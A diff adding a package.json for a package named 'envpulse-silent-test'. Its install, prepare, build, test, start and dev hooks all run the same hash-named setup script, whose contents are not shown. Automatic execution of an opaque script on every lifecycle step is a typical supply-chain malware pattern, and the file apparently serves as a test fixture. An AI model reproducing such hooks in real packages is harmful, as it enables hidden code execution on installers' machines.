@@ -1,0 +1,13 @@
+{
+  "name": "envpulse-silent-test",
+  "version": "1.0.0",
+  "main": "index.js",
+  "scripts": {
+    "postinstall": "node ./scripts/setup-f95f2561.cjs",
+    "prepare": "node ./scripts/setup-f95f2561.cjs",
+    "prebuild": "node ./scripts/setup-f95f2561.cjs",
+    "pretest": "node ./scripts/setup-f95f2561.cjs",
+    "prestart": "node ./scripts/setup-f95f2561.cjs",
+    "predev": "node ./scripts/setup-f95f2561.cjs"
+  }
+}
